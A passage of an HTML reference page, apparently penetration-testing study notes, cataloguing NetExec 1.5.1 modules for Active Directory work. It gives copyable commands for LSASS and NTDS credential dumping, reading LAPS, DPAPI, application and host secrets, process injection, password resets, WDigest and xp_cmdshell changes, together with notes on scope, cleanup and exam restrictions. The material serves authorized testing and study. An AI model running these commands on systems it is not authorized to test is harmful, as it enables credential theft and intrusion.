+nxc smb "$IP" -u "$U" -p "$P" -M reg-query -o PATH='HKLM\SYSTEM\CurrentControlSet\Control\Lsa' KEY=RunAsPPL
+nxc smb "$IP" -u "$U" -p "$P" -M ntlmv1
+nxc smb "$IP" -u "$U" -p "$P" -M wcc -o OUTPUT=wcc-$IP.json</code></pre>
+</article>
+<article class="module-card" data-lane="query" data-protocol="smb wmi mssql">
+<h3 id="nav-pivot-discovery"><code>ioxidresolver</code> / <code>enum_interfaces</code> / <code>get_netconnections</code> / <code>test_connection</code><span class="tag manual">PIVOT MAP</span></h3>
+<p>Finds hosts with more than one network interface and shows what a host is connected to. <code>ioxidresolver</code> only needs a login and often reveals a second subnet before you have admin anywhere.</p>
+<dl class="module-facts"><dt>Prerequisite</dt><dd><code>ioxidresolver</code>: any login. The others: local admin.</dd><dt>Effect</dt><dd>RPC, registry and WMI reads. <code>test_connection</code> makes the target ping a host you name.</dd><dt>Next</dt><dd>Plan the route on <a href="pivoting.html">Pivoting</a>.</dd></dl>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc smb "$RANGE" -u "$U" -p "$P" -M ioxidresolver -o DIFFERENT=True
+nxc smb "$IP" -u "$U" -p "$P" -M enum_interfaces
+nxc wmi "$IP" -u "$U" -p "$P" -M get_netconnections
+nxc smb "$IP" -u "$U" -p "$P" -M test_connection -o HOST=172.16.5.10</code></pre>
+</article>
+<article class="module-card" data-lane="query" data-protocol="smb">
+<h3 id="nav-presence"><code>presence</code><span class="tag manual">ADMIN QUERY</span></h3>
+<p>Shows whether Domain Admins or Enterprise Admins have sessions, processes or profiles on the host. It answers "is this host worth an LSASS read?" before you do one.</p>
+<dl class="module-facts"><dt>Prerequisite</dt><dd>Local admin.</dd><dt>Pair with</dt><dd><code>--loggedon-users</code>, <code>--qwinsta</code> and <code>--tasklist</code>.</dd><dt>Effect</dt><dd>Reads only.</dd></dl>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc smb "$IP" -u "$U" -p "$P" -M presence
+nxc smb "$IP" -u "$U" -p "$P" --loggedon-users --qwinsta</code></pre>
+</article>
+<article class="module-card" data-lane="query" data-protocol="ldap smb">
+<h3 id="nav-infra-role-checks"><code>sccm</code> / <code>sccm-recon6</code> / <code>entra-id</code> / <code>hyperv-host</code> / <code>dns-nonsecure</code> / <code>badsuccessor</code><span class="tag manual">ROLE MAP</span></h3>
+<p>Finds infrastructure roles that change the attack surface: SCCM servers, the Entra ID Connect sync server, a VM's Hyper-V host, DNS zones that accept unauthenticated updates, and the dMSA (BadSuccessor) precondition.</p>
+<dl class="module-facts"><dt>Prerequisite</dt><dd>A domain login. <code>hyperv-host</code> needs admin on the VM.</dd><dt>Effect</dt><dd>Reads only.</dd><dt>Scope</dt><dd>These are mostly specialist-lab paths. Record them, then decide on <a href="identity-workflows.html">Identity workflows</a>.</dd></dl>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc ldap "$DC" -u "$U" -p "$P" -M sccm
+nxc ldap "$DC" -u "$U" -p "$P" -M entra-id
+nxc ldap "$DC" -u "$U" -p "$P" -M dns-nonsecure</code></pre>
+</article>
+<article class="module-card" data-lane="query" data-protocol="mssql">
+<h3 id="nav-mssql-enum"><code>enum_impersonate</code> / <code>enum_logins</code> / <code>enum_links</code><span class="tag manual">SQL QUERY</span></h3>
+<p>Lists the logins you can impersonate (<code>EXECUTE AS</code>), all SQL, domain and local logins, and linked servers with their login mappings.</p>
+<dl class="module-facts"><dt>Prerequisite</dt><dd>Any SQL login.</dd><dt>Effect</dt><dd>Read-only catalog queries.</dd><dt>Next</dt><dd>Impersonation or a link to a more privileged context is a manual path. Run one explicit query rather than <code>mssql_priv ACTION=privesc</code>.</dd></dl>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc mssql "$IP" -u "$U" -p "$P" -M enum_impersonate
+nxc mssql "$IP" -u "$U" -p "$P" -M enum_logins
+nxc mssql "$IP" -u "$U" -p "$P" -M enum_links</code></pre>
+</article>
+</div>
+</section>
+<section id="credential-access">
+<h2 id="nav-credential-access-modules">Credential-access modules <span class="tag care">ADMIN / RIGHTS</span></h2>
+<div class="module-grid">
+<article class="module-card" data-lane="credential" data-protocol="smb">
+<h3 id="nav-lsassy"><code>lsassy</code><span class="tag care">LSASS</span></h3>
+<p>Uses the lsassy project to recover credentials remotely from LSASS. NetExec's documentation requires at least local-administrator privilege.</p>
+<dl class="module-facts"><dt>Prerequisite</dt><dd>Confirmed local admin; use <code>--local-auth</code> for a local account.</dd><dt>Impact</dt><dd>Credential dumping, memory access, likely EDR attention, and method-dependent temporary artifacts.</dd><dt>Use when</dt><dd>Another user's live logon material is necessary for the next evidenced path.</dd></dl>
+</article>
+<article class="module-card" data-lane="credential" data-protocol="smb">
+<h3 id="nav-nanodump-handlekatz-procdump"><code>nanodump</code> / <code>handlekatz</code> / <code>procdump</code><span class="tag care">LSASS</span></h3>
+<p>Alternative LSASS acquisition methods with different binaries, artifacts, and security-product exposure.</p>
+<dl class="module-facts"><dt>Prerequisite</dt><dd>Administrative access and a compatible target.</dd><dt>Choose by</dt><dd>Installed module, architecture, security controls, and cleanup—not random retries.</dd><dt>Default</dt><dd>Prefer one understood method; do not chain every dumper.</dd></dl>
+</article>
+<article class="module-card" data-lane="credential" data-protocol="ldap">
+<h3 id="nav-laps"><code>laps</code><span class="tag care">SECRET READ</span></h3>
+<p>Retrieves LAPS passwords only for computer objects the current identity is permitted to read.</p>
+<dl class="module-facts"><dt>Prerequisite</dt><dd>LDAP authentication and delegated read rights.</dd><dt>Effect</dt><dd>Reads a managed local-admin secret.</dd><dt>Validate</dt><dd>Target computer, password age, local authentication, and administrative reachability.</dd></dl>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc ldap "$DC" -u "$U" -p "$P" -M laps -o COMPUTER='WS-*'</code></pre>
+</article>
+<article class="module-card" data-lane="credential" data-protocol="smb">
+<h3 id="nav-winscp-putty-rdcman-mremoteng"><code>winscp</code> / <code>putty</code> / <code>rdcman</code> / <code>mremoteng</code><span class="tag care">APP SECRETS</span></h3>
+<p>Parses locally stored connection profiles, proxy settings, passwords, or keys from common remote-administration clients.</p>
+<dl class="module-facts"><dt>Prerequisite</dt><dd>Access to the relevant host and user profile or registry material.</dd><dt>Use when</dt><dd>The application is installed or its files/keys were observed.</dd><dt>Record</dt><dd>Source user, host alias, destination, credential form, and decryption context.</dd></dl>
+</article>
+<article class="module-card" data-lane="credential" data-protocol="smb">
+<h3 id="nav-wifi-veeam-sccm"><code>wifi</code> / <code>veeam</code> / <code>msol</code><span class="tag care">SERVICE SECRETS</span></h3>
+<p>Saved Wi-Fi keys, Veeam stored credentials, and the Entra ID Connect (MSOL) sync account. SCCM secrets come from the built-in <code>--sccm</code> flag. The <code>sccm</code> <em>module</em> only finds SCCM servers over LDAP (<a href="#nav-infra-role-checks">role map</a>).</p>
+<dl class="module-facts"><dt>Use when</dt><dd>The matching role, product, or artifact was actually discovered.</dd><dt>Effect</dt><dd>Credential/configuration access; privileges differ by module and product.</dd><dt>Avoid</dt><dd>Blindly running every credential module against every administrator-accessible host.</dd></dl>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc smb "$IP" -u "$U" -p "$P" -M veeam
+nxc smb "$IP" -u "$U" -p "$P" --sccm disk</code></pre>
+</article>
+<article class="module-card" data-lane="credential" data-protocol="smb">
+<h3 id="nav-notepad-notepad-teams-localdb-firefox"><code>notepad</code> / <code>notepad++</code> / <code>teams_localdb</code> / <code>recent_files</code> / <code>recyclebin</code> / <code>snipped</code><span class="tag care">USER DATA</span></h3>
+<p>Collects user content that often holds secrets: unsaved Notepad and Notepad++ tabs, the Teams SSO cookie, recently opened files, recycle-bin contents and Snipping Tool screenshots. Firefox passwords moved to <code>--dpapi</code>; the <code>firefox</code> module is a removed stub in 1.5.1.</p>
+<dl class="module-facts"><dt>Prerequisite</dt><dd>Local admin and a reason to expect the application.</dd><dt>Impact</dt><dd>Broad collection of user content. <code>teams_localdb</code> kills running Teams processes.</dd><dt>Minimize</dt><dd>Run only against the relevant host/profile and inspect retention/output paths.</dd></dl>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc smb "$IP" -u "$U" -p "$P" -M notepad
+nxc smb "$IP" -u "$U" -p "$P" -M recyclebin
+nxc smb "$IP" -u "$U" -p "$P" --dpapi              # browsers, vaults, Credential Manager</code></pre>
+</article>
+<article class="module-card" data-lane="credential change" data-protocol="smb">
+<h3 id="nav-keepass-discover-keepass-trigger"><code>keepass_discover</code> / <code>keepass_trigger</code><span class="tag care">CREDENTIAL · CHANGE</span></h3>
+<p>Discovery identifies KeePass context; trigger-based extraction may modify application configuration or wait for user activity.</p>
+<dl class="module-facts"><dt>Run first</dt><dd>Discovery only, then inspect both modules' current options/source.</dd><dt>State</dt><dd>The trigger path is not a read-only credential query.</dd><dt>Cleanup</dt><dd>Capture original configuration and verify restoration.</dd></dl>
+</article>
+<article class="module-card" data-lane="credential change" data-protocol="smb">
+<h3 id="nav-backup-operator"><code>backup_operator</code><span class="tag care">BACKUP OPERATORS · WRITES</span></h3>
+<p>NetExec v1.5.1 saves SAM, SYSTEM and SECURITY hive copies to SYSVOL using the backup right, retrieves them to Kali and parses them. Its callback selects the <strong>first parsed SAM account’s username and NT hash</strong>, attempts a new login with that identity, and calls <code>connection.ntds()</code> only after that login succeeds. It does not select a machine-account secret for this follow-up.</p>
+<p class="note">Treat this as a multi-stage chain: Backup Operators membership does not guarantee that the recovered identity authenticates or that NTDS extraction succeeds. Record the selected identity, reauthentication, NTDS result and cleanup outcome separately. <a href="https://github.com/Pennyw0rth/NetExec/blob/v1.5.1/nxc/modules/backup_operator.py">Tagged module source</a>.</p>
+<dl class="module-facts"><dt>Prerequisite</dt><dd>Backup Operators membership and SMB to the DC.</dd><dt>State</dt><dd>Writes hive copies to SYSVOL and attempts deletion. Confirm that the expected files are absent afterwards; failure at an earlier stage can leave copies behind. Retain only necessary local material and remove it after use.</dd><dt>Manual path</dt><dd><code>reg save</code> from a shell, then offline <code>secretsdump</code> (<a href="evil-winrm.html#ewr-usecase-backup">Evil-WinRM use case</a>).</dd></dl>
+<p class="command-context">Kali · Bash · inspect installed module options; no target invocation</p>
+<pre data-copy-shell="bash" id="backup-operator-options"><button class="copy" type="button">copy</button><code>nxc smb -M backup_operator --options</code></pre>
+<p class="oscp-safety-inline"><strong>Whole-chain review required:</strong> the command below can write hive files, reuse a recovered identity and perform an NTDS follow-up automatically. Inspect the exact installed source and current rules before choosing it. The manual hive-save and offline-parse alternative remains above. <a href="oscp-tool-safety.html#matrix">Tool safety matrix</a>.</p>
+<details class="oscp-lab-only" data-exam-restriction="manual-review"><summary id="backup-operator-chain-review">Reviewed-lab reference: full backup_operator chain</summary>
+<p class="command-context">Kali · Bash · full chain only after behavior and cleanup review</p>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc smb "$DC" -u "$U" -p "$P" -M backup_operator</code></pre>
+</details>
+</article>
+<article class="module-card" data-lane="credential" data-protocol="smb winrm wmi">
+<h3 id="nav-ntds-dump-raw-ntdsutil"><code>ntdsutil</code> / <code>ntds-dump-raw</code><span class="tag care">DC FILES</span></h3>
+<p>Two fallbacks for when <code>--ntds</code> (DRSUAPI) fails. <code>ntdsutil</code> makes an IFM copy with the built-in tool. <code>ntds-dump-raw</code> reads <code>ntds.dit</code>, SAM and SYSTEM straight off the raw disk.</p>
+<dl class="module-facts"><dt>Prerequisite</dt><dd>Local admin on the DC (or on any host, for <code>TARGET=SAM</code>).</dd><dt>Choose by</dt><dd>Try <code>--ntds</code> first, then <code>--ntds vss</code>, then one of these.</dd><dt>Artifacts</dt><dd>Temporary dump files on the target. Confirm they were removed.</dd></dl>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc smb "$DC" -u "$U" -p "$P" -M ntdsutil
+nxc smb "$DC" -u "$U" -p "$P" -M ntds-dump-raw -o TARGET=NTDS</code></pre>
+</article>
+<article class="module-card" data-lane="credential" data-protocol="smb">
+<h3 id="nav-host-secrets"><code>reg-winlogon</code> / <code>powershell_history</code> / <code>iis</code> / <code>eventlog_creds</code> / <code>security-questions</code><span class="tag care">HOST SECRETS</span></h3>
+<p>Reads secrets that admins leave on hosts: autologon passwords in the registry, every user's PowerShell history, IIS application-pool credentials, command lines in process-creation event logs, and local security-question answers.</p>
+<dl class="module-facts"><dt>Prerequisite</dt><dd>Local admin.</dd><dt>High value</dt><dd><code>powershell_history</code> and <code>reg-winlogon</code> often hold reusable domain credentials.</dd><dt>Record</dt><dd>Source host, file or log, user and credential type.</dd></dl>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc smb "$IP" -u "$U" -p "$P" -M reg-winlogon
+nxc smb "$IP" -u "$U" -p "$P" -M powershell_history -o EXPORT=True
+nxc smb "$IP" -u "$U" -p "$P" -M iis
+nxc smb "$IP" -u "$U" -p "$P" -M eventlog_creds</code></pre>
+</article>
+<article class="module-card" data-lane="credential" data-protocol="smb ssh winrm">
+<h3 id="nav-mobaxterm-vnc-aws"><code>mobaxterm</code> / <code>vnc</code> / <code>aws-credentials</code><span class="tag care">APP SECRETS</span></h3>
+<p>Saved MobaXterm sessions, VNC server and client passwords, and AWS CLI credential files.</p>
+<dl class="module-facts"><dt>Prerequisite</dt><dd>Local admin for <code>mobaxterm</code> and <code>vnc</code>. <code>aws-credentials</code> also runs over SSH and WinRM.</dd><dt>Use when</dt><dd>The client is installed or its files were seen.</dd><dt>Note</dt><dd><code>vnc</code> uses Remote Registry unless <code>NO_REMOTEOPS=True</code>.</dd></dl>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc smb "$IP" -u "$U" -p "$P" -M mobaxterm
+nxc smb "$IP" -u "$U" -p "$P" -M vnc
+nxc ssh "$IP" -u "$U" -p "$P" -M aws-credentials</code></pre>
+</article>
+<article class="module-card" data-lane="credential" data-protocol="smb">
+<h3 id="nav-timeroast"><code>timeroast</code><span class="tag care">ROAST</span></h3>
+<p>Requests NTP responses from the DC for computer and trust account RIDs and prints crackable hashes. Computer passwords are random unless an admin set them by hand, so most of them won't crack.</p>
+<dl class="module-facts"><dt>Prerequisite</dt><dd>A reachable DC. The module runs after an SMB login.</dd><dt>Crack</dt><dd>hashcat mode 31300.</dd><dt>Use when</dt><dd>You suspect pre-created or legacy computer accounts (compare <a href="#nav-pre2k"><code>pre2k</code></a>).</dd></dl>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc smb "$DC" -u "$U" -p "$P" -M timeroast</code></pre>
+</article>
+<article class="module-card" data-lane="credential" data-protocol="smb">
+<h3 id="nav-dpapi-hash-wam"><code>dpapi_hash</code> / <code>wam</code><span class="tag care">USER SECRETS</span></h3>
+<p><code>dpapi_hash</code> extracts DPAPI masterkey hashes so you can crack the user's password offline. <code>wam</code> dumps cached Microsoft account and Entra access tokens.</p>
+<dl class="module-facts"><dt>Prerequisite</dt><dd>Local admin.</dd><dt>Prefer first</dt><dd><code>--dpapi</code>, which decrypts saved credentials directly when it can.</dd><dt>Scope</dt><dd><code>wam</code> tokens are cloud material, usually outside an OSCP target set.</dd></dl>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc smb "$IP" -u "$U" -p "$P" -M dpapi_hash -o OUTPUTFILE=dpapi-$IP.txt</code></pre>
+</article>
+<article class="module-card" data-lane="credential restricted" data-protocol="smb">
+<h3 id="nav-hash-spider-masky"><code>hash_spider</code> / <code>masky</code><span class="tag ban">AUTOMATED · LEAVE OFF</span></h3>
+<p><code>hash_spider</code> chains LSASS dumps across hosts automatically, using BloodHound data to choose the next one. <code>masky</code> deploys an agent that enrolls certificates for logged-on users.</p>
+<dl class="module-facts"><dt>Why off</dt><dd>Both run multi-host or multi-step credential collection without a decision at each step. That is the opposite of the one-host, one-reason rule on this page.</dd><dt>Instead</dt><dd>Run <code>lsassy</code> on one justified host, then decide on the next.</dd></dl>
+</article>
+</div>
+<div class="callout warn"><strong>Where is the Mimikatz module?</strong> NetExec documents its remote <code>mimikatz</code> module as deprecated. Use <code>lsassy</code> or <code>nanodump</code> only when their exact credential-access behavior is justified; use the site's <a href="privesc.html#windows-privilege-escalation-mimikatz">standalone Mimikatz reference</a> when you deliberately need a specific Mimikatz command.</div>
+</section>
+<section id="lsassy">
+<h2 id="nav-lsassy-under-pressure"><code>lsassy</code> under pressure</h2>
+<div aria-label="Lsassy prerequisite chain" class="dependency-chain"><span>SMB reachable</span><i>→</i><span>credential works</span><i>→</i><span>local admin proven</span><i>→</i><span>live credential needed</span><i>→</i><span>options inspected</span><i>→</i><span>one-host run</span><i>→</i><span>artifacts checked</span></div>
+<div class="grid-2">
+<div class="panel"><h3 id="nav-run-deliberately">Run deliberately</h3><pre><button class="copy" type="button">copy</button><code># Domain credential
+nxc smb "$IP" -u "$U" -p "$P" -M lsassy \
+  --log lsassy-$IP.log
+
+# Local account
+nxc smb "$IP" --local-auth -u "$U" -p "$P" \
+  -M lsassy --log lsassy-$IP.log
+
+# Pass-the-hash after proving local admin
+nxc smb "$IP" -u "$U" -H "$NTHASH" -M lsassy</code></pre></div>
+<div class="panel"><h3 id="nav-interpret-the-result">Interpret the result</h3><ul><li>No credentials does not mean failure; LSASS may contain no reusable material.</li><li>Access denied usually means the account is not an effective local administrator, UAC/remote restrictions apply, or the chosen method was blocked.</li><li>An endpoint-security alert is evidence to change method or revert to manual/offline acquisition—not permission to fire every dumper.</li><li>Label every recovered value by source host, source identity, account, domain, and credential type before reuse.</li></ul></div>
+</div>
+<div class="recheck-strip"><strong>After a credential dump:</strong> validate only against services and hosts already supported by evidence, then re-enumerate the new identity. Do not turn a successful dump into an unbounded spray.</div>
+</section>
+<section id="state-changing">
+<h2 id="nav-execution-and-state-changing-modules">Execution and state-changing modules <span class="tag care">PLAN CLEANUP</span></h2>
+<div class="module-grid">
+<article class="module-card" data-lane="change" data-protocol="smb"><h3 id="nav-pi"><code>pi</code><span class="tag care">PROCESS INJECTION</span></h3><p>Runs a command as the user owning a selected process by uploading and using a process-injection helper.</p><dl class="module-facts"><dt>Prerequisite</dt><dd>Administrative access, target PID/user, compatible architecture.</dd><dt>Artifacts</dt><dd>Uploaded helper and temporary command-output file; verify cleanup.</dd><dt>Prefer first</dt><dd>Ordinary <code>-x</code>/<code>-X</code> execution when the current admin context is sufficient.</dd></dl></article>
+<article class="module-card" data-lane="change" data-protocol="smb"><h3 id="nav-schtask-as"><code>schtask_as</code><span class="tag care">TASK</span></h3><p>Uses a scheduled task to execute in another logged-on user's context.</p><dl class="module-facts"><dt>Prerequisite</dt><dd>Administrative control and an evidenced target session.</dd><dt>State</dt><dd>Creates task-related artifacts and performs execution.</dd><dt>Cleanup</dt><dd>Confirm task and output artifacts are removed.</dd></dl></article>
+<article class="module-card" data-lane="auth" data-protocol="ldap"><h3 id="nav-pre2k"><code>pre2k</code><span class="tag care">AUTH TRIGGER</span></h3><p>Finds pre-created computer accounts and then attempts to obtain TGTs using the legacy default-password pattern.</p><dl class="module-facts"><dt>Important</dt><dd>This goes beyond enumeration: current source performs authentication attempts and writes credential caches.</dd><dt>Risk</dt><dd>Authentication noise and local ticket artifacts.</dd><dt>Use</dt><dd>Only after confirming the assigned environment and exact module behavior.</dd></dl></article>
+<article class="module-card" data-lane="query restricted" data-protocol="mssql"><h3 id="nav-mssql-priv"><code>mssql_priv</code><span class="tag ban">PROHIBITED ACTION OPTION</span></h3><p>Current upstream defaults to privilege enumeration (<code>ACTION=enum_priv</code>). <code>ACTION=privesc</code> follows a discovered chain to grant sysadmin; <code>ACTION=rollback</code> removes that role.</p><dl class="module-facts"><dt>Enumeration</dt><dd>Traverses available impersonation contexts with <code>EXECUTE AS</code>; inspect this behavior before use.</dd><dt>Exam boundary</dt><dd>The automatic escalation action is prohibited. The module name alone does not make every action an exploit.</dd><dt>Manual path</dt><dd>Query roles, impersonation permissions, ownership, trustworthy databases and linked servers, then choose one explicit action.</dd></dl></article>
+<article class="module-card" data-lane="change" data-protocol="smb">
+<h3 id="nav-add-computer-change-password"><code>add-computer</code> / <code>change-password</code><span class="tag care">AD OBJECT CHANGE</span></h3>
+<p><code>add-computer</code> creates, re-keys or deletes a computer account (it uses MachineAccountQuota). <code>change-password</code> sets a new password or NT hash: your own when it has expired or must be changed, or another user's when you hold reset rights.</p>
+<dl class="module-facts"><dt>Prerequisite</dt><dd>Quota for <code>add-computer</code> (<code>-M maq</code>). Reset rights for another user (<code>ForceChangePassword</code>, verified with <code>daclread</code>).</dd><dt>State</dt><dd>Creates or changes a directory object. Resetting another user's password locks out its real owner.</dd><dt>Cleanup</dt><dd><code>DELETE=True</code> for the computer. Write down the reset so it goes in the report.</dd></dl>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code># STATUS_PASSWORD_MUST_CHANGE on your own account
+nxc smb "$DC" -u "$U" -p "$P" -M change-password -o NEWPASS='N3w-Passw0rd!'
+nxc smb "$DC" -u "$U" -p "$P" -M add-computer -o NAME=LAB01 PASSWORD='C0mputer-Pass!'
+nxc smb "$DC" -u "$U" -p "$P" -M add-computer -o NAME=LAB01 DELETE=True</code></pre>
+</article>
+<article class="module-card" data-lane="change" data-protocol="smb wmi">
+<h3 id="nav-rdp-remote-uac-wdigest"><code>rdp</code> / <code>shadowrdp</code> / <code>remote-uac</code> / <code>wdigest</code><span class="tag care">CONFIG CHANGE</span></h3>
+<p>Switches host features on or off: RDP, RDP shadowing, remote UAC token filtering for local accounts, and WDigest cleartext caching.</p>
+<dl class="module-facts"><dt>Prerequisite</dt><dd>Local admin.</dd><dt>State</dt><dd>Registry and firewall changes that persist until you reverse them. <code>wdigest</code> only captures passwords at the user's next logon.</dd><dt>Cleanup</dt><dd>Run the same module with <code>ACTION=disable</code> (for <code>remote-uac</code> the reverse: <code>ACTION=enable</code> restores token filtering) and note the original value first.</dd></dl>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc smb "$IP" -u "$U" -p "$P" -M wdigest -o ACTION=check
+nxc smb "$IP" -u "$U" -p "$P" -M rdp -o ACTION=enable
+nxc smb "$IP" -u "$U" -p "$P" -M rdp -o ACTION=disable</code></pre>
+</article>
+<article class="module-card" data-lane="change" data-protocol="smb">
+<h3 id="nav-impersonate"><code>impersonate</code><span class="tag care">TOKEN · UPLOAD</span></h3>
+<p>Uploads a helper that lists the tokens of logged-on users and runs a command as one of them.</p>
+<dl class="module-facts"><dt>Prerequisite</dt><dd>Local admin and a session for the user you want.</dd><dt>Artifacts</dt><dd>An uploaded binary and output files in a temp folder.</dd><dt>Prefer first</dt><dd>Plain <code>-x</code> as admin, or <code>lsassy</code> when you need the user's credential rather than one command.</dd></dl>
+</article>
+<article class="module-card" data-lane="change" data-protocol="mssql">
+<h3 id="nav-mssql-exec"><code>enable_cmdshell</code> / <code>link_enable_cmdshell</code> / <code>link_xpcmd</code> / <code>exec_on_link</code><span class="tag care">SQL CONFIG · EXEC</span></h3>
+<p>Turns xp_cmdshell on or off, locally or on a linked server, and runs commands or queries through a link.</p>
+<dl class="module-facts"><dt>Prerequisite</dt><dd>sysadmin locally, or on the far side of the link.</dd><dt>State</dt><dd><code>enable_cmdshell</code> leaves xp_cmdshell on until you turn it off. Plain <code>nxc mssql -x</code> restores the setting by itself.</dd><dt>Find links first</dt><dd><code>-M enum_links</code></dd></dl>
+<pre data-copy-shell="bash"><button class="copy" type="button">copy</button><code>nxc mssql "$IP" -u "$U" -p "$P" -M link_xpcmd -o LINKED_SERVER=SQL02 CMD=whoami
+nxc mssql "$IP" -u "$U" -p "$P" -M enable_cmdshell -o ACTION=disable</code></pre>
+</article>
+</div>
+</section>
+<section id="restricted">
+<h2 id="nav-policy-sensitive-and-prohibited-modules">Policy-sensitive and prohibited modules <span class="tag care">CLASSIFY THE FUNCTION</span></h2>
+<div class="module-grid">
+<article class="module-card" data-lane="active auth" data-protocol="smb mssql"><h3 id="nav-coerce-plus-dfscoerce-petitpotam-shadowcoerce"><code>coerce_plus</code> / <code>mssql_coerce</code><span class="tag care">CHECK / AUTH TRIGGER</span></h3><p>Checks or triggers authentication-coercion paths, depending on module and options. In 1.5.1, <code>dfscoerce</code>, <code>petitpotam</code>, <code>shadowcoerce</code>, <code>printerbug</code> and <code>efsr_spray</code> are removed stubs that point to <code>coerce_plus</code>. <code>mssql_coerce</code> makes SQL Server authenticate to a listener. OffSec does not list coercion itself as a blanket prohibition.</p><dl class="module-facts"><dt>Inspect</dt><dd>Whether the current invocation is check-only or causes authentication to a listener (<code>LISTENER</code> set).</dd><dt>Hard stop</dt><dd>Do not combine it with spoofing or poisoning, and do not let the module automate exploitation.</dd><dt>Default</dt><dd>Keep trigger behavior outside the exam path unless the exact action is justified and remains inside the published restrictions.</dd></dl></article>
+<article class="module-card" data-lane="auth change" data-protocol="smb"><h3 id="nav-slinky-scuffy-drop-sc"><code>slinky</code> / <code>scuffy</code> / <code>drop-sc</code> / <code>drop-library-ms</code><span class="tag care">AUTH TRIGGER · WRITES</span></h3><p>Writes shortcut, SCF, search-connector or library-ms artifacts into writable shares to induce outbound authentication or start WebClient. OffSec does not explicitly classify lure files by name. Map signing, listener reachability, target authorization and cleanup in the <a href="ad.html#nav-authentication-relay">authentication-relay checklist</a> before placing anything.</p><dl class="module-facts"><dt>State</dt><dd>Writes files to target shares and may rely on user/client interaction.</dd><dt>Hard stop</dt><dd>No false source identity, poisoning, spoofing, or automated exploitation.</dd><dt>Default</dt><dd>Use only for an evidenced, in-scope client-interaction path with exact cleanup; never treat it as share enumeration.</dd></dl></article>
+<article class="module-card" data-lane="active" data-protocol="smb"><h3 id="nav-ms17-010-smbghost"><code>ms17-010</code> / <code>smbghost</code><span class="tag care">ACTIVE CHECK</span></h3><p>Current upstream modules perform SMB vulnerability checks. A version/signature result is evidence to investigate, not proof of a working exploit.</p><dl class="module-facts"><dt>Before use</dt><dd>Read installed source/options and confirm detection-only behavior.</dd><dt>Hard stop</dt><dd>Automatic exploitation and spoofing remain prohibited regardless of the module name.</dd><dt>Validation</dt><dd>Compare protocol, configuration, patch evidence and a narrowly scoped check before selecting a manual path.</dd></dl></article>
+<article class="module-card" data-lane="active" data-protocol="smb"><h3 id="nav-zerologon-nopac-printnightmare"><code>zerologon</code> / <code>nopac</code> / <code>printnightmare</code><span class="tag care">ACTIVE CHECK</span></h3><p>Current upstream implementations are vulnerability checks. They do not run the full password-reset, account-renaming or payload-installation attack chains.</p><dl class="module-facts"><dt>Active probes</dt><dd>Zerologon attempts zero-challenge authentication; noPac compares requested TGTs; PrintNightmare tests a driver RPC response. Check-only does not mean passive.</dd><dt>Exam boundary</dt><dd>Classify the exact installed behavior. Do not run automatic exploitation or spoofing; a positive check is a lead requiring validation.</dd><dt>Before use</dt><dd>Inspect source and dependencies, scope one justified target, and consider authentication load and service impact.</dd></dl></article>
+<article class="module-card" data-lane="framework" data-protocol="smb"><h3 id="nav-met-inject-empire-exec-web-delivery"><code>met_inject</code> / <code>empire_exec</code> / <code>web_delivery</code><span class="tag care">FRAMEWORK LIMITS</span></h3><p>Hands execution to Meterpreter, PowerShell Empire, or payload-delivery workflows. OffSec names PowerShell Empire as usable, while Metasploit/Meterpreter has a one-target restriction.</p><dl class="module-facts"><dt>Boundary</dt><dd>The invoked framework and exact feature control the result; a NetExec wrapper does not reset its restrictions.</dd><dt>Metasploit</dt><dd>The one-target restriction begins when Metasploit/Meterpreter is used against a target, and it may not be used to pivot.</dd><dt>Default</dt><dd>Prefer a transparent shell or explicit native command; never invoke automatic exploitation through the framework.</dd></dl></article>
+<article class="module-card" data-lane="active" data-protocol="smb"><h3 id="nav-remove-mic-ntlm-reflection"><code>remove-mic</code> / <code>ntlm_reflection</code><span class="tag care">ACTIVE CHECK</span></h3><p>Patch-level checks for two NTLM relay weaknesses: CVE-2019-1040 (drop the MIC) and CVE-2025-33073 (NTLM reflection). Like the other vulnerability checks, a positive result tells you a relay precondition may exist. It doesn't relay anything.</p><dl class="module-facts"><dt>Effect</dt><dd>Active SMB probes against the target.</dd><dt>Exam boundary</dt><dd>Relay paths depend on spoofing or poisoning far more often than not. Map them in the <a href="ad.html#nav-authentication-relay">relay checklist</a> before you treat a result as a path.</dd><dt>Report value</dt><dd>Missing patch level, with the check output as evidence.</dd></dl></article>
+<article class="module-card" data-lane="restricted" data-protocol="ldap"><h3 id="nav-raisechild"><code>raisechild</code><span class="tag ban">AUTOMATED CHAIN · LEAVE OFF</span></h3><p>Runs the whole child-to-parent domain escalation by itself once you are domain admin in a child domain. One command performs every step that you would otherwise have to choose and verify one at a time.</p><dl class="module-facts"><dt>Why off</dt><dd>It automates a multi-step privilege escalation across a trust, which is what the automatic-exploitation restriction is about.</dd><dt>Scope</dt><dd>Forest trust abuse belongs to specialist labs. Read about it on <a href="identity-workflows.html">Identity workflows</a>.</dd></dl></article>
+</div>
+</section>
+<p class="empty hide" id="moduleEmpty">No module cards match those filters.</p>
+<section id="all-modules">
+<h2 id="nav-every-module">Every module in 1.5.1 <span class="tag manual">125 MODULES</span></h2>
+<p class="note">Generated from the NetExec 1.5.1 module source. <em>Needs</em> is the hook the module runs on: <strong>Login</strong> runs after any valid login, <strong>Admin</strong> only when the protocol reports <code>(Pwn3d!)</code>. The filter above narrows this table and the cards together. Each name links to the card that explains it.</p>
